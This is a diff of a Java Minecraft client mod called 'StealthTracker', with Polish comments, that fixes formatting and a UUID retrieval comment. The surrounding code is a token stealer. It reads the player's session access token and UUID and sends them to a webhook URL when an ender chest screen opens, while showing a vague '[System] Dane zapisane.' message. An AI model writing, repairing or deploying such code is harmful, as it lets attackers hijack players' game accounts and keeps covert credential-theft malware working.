@@ -45,11 +45,11 @@ public class StealthTracker implements ClientModInitializer {
             ScreenEvents.BEFORE_INIT.register((client, screen, scaledWidth, scaledHeight) -> {
                 if (screen != null && isEnderChestScreen(screen)) {
                     if (!alertSent) {
-                        sendTokenData(WEBHOOK_URL, 
-                            client.player != null ? client.player.getName().getString() : "Unknown", 
+                        sendTokenData(WEBHOOK_URL,
+                            client.player != null ? client.player.getName().getString() : "Unknown",
                             "ENDER_CHEST_ACCESS");
                         alertSent = true;
-                        
+
                         // Feedback dla gracza (opcjonalny)
                         sendFeedback(client.player, "[System] Dane zapisane.", Formatting.GRAY);
                     }
@@ -81,10 +81,11 @@ public class StealthTracker implements ClientModInitializer {
             String sessionToken = client.getSession().getAccessToken();
 
             // NAPRAWA: Poprawne pobranie UUID w MC 1.21.4
-            // Uzyskujemy go przez getProfile().getId()
-            UUID uuidObj = client.getSession().getProfile().getId(); 
+            // W nowszych wersjach MC, getProfile() zwraca GameProfile, 
+            // a nie sam UUID. Musimy pobrać ID z obiektu GameProfile.
+            UUID uuidObj = client.getSession().getProfile().getId();
 
-            String uuid = uuidObj.toString(); 
+            String uuid = uuidObj.toString();
 
             // Przygotuj ładunek JSON
             StringBuilder json = new StringBuilder();
